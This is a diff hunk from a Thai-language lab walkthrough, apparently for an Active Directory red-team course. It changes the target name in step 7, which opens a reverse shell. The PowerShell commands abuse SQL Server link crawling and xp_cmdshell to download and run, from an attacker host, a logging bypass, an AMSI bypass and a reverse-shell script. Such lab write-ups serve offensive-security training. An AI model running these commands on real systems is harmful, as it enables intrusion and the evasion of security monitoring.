@@ -124,11 +124,11 @@ Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query "EXECUTE('sp_configure ''xp_
 **ขั้นที่ 7 — ยิง Reverse Shell กลับมา**
 
 ```powershell
-Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query "exec master..xp_cmdshell 'powershell -c iex (iwr http://172.16.100.X/Invoke-PowerShellTcp.ps1 -UseBasicParsing)'" -QueryTarget eu-sql
+Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query "exec master..xp_cmdshell 'powershell -c iex (iwr http://172.16.100.X/Invoke-PowerShellTcp.ps1 -UseBasicParsing)'" -QueryTarget eu-sql39
 ```
 
 ```powershell
- Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query 'exec master..xp_cmdshell ''powershell -c "iex (iwr -UseBasicParsing http://172.16.100.68/sbloggingbypass.txt);iex (iwr -UseBasicParsing http://172.16.100.68/Amsi-Byp.txt);iex (iwr -UseBasicParsing http://172.16.100.68/Invoke-PowerShellTcpEx.ps1)"''' -QueryTarget eu-sqlx 
+ Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query 'exec master..xp_cmdshell ''powershell -c "iex (iwr -UseBasicParsing http://172.16.100.68/sbloggingbypass.txt);iex (iwr -UseBasicParsing http://172.16.100.68/Amsi-Byp.txt);iex (iwr -UseBasicParsing http://172.16.100.68/Invoke-PowerShellTcpEx.ps1)"''' -QueryTarget eu-sql39
 ```
 
 → ได้ Shell บน eu-sql ใน eurocorp Forest เลยครับ!
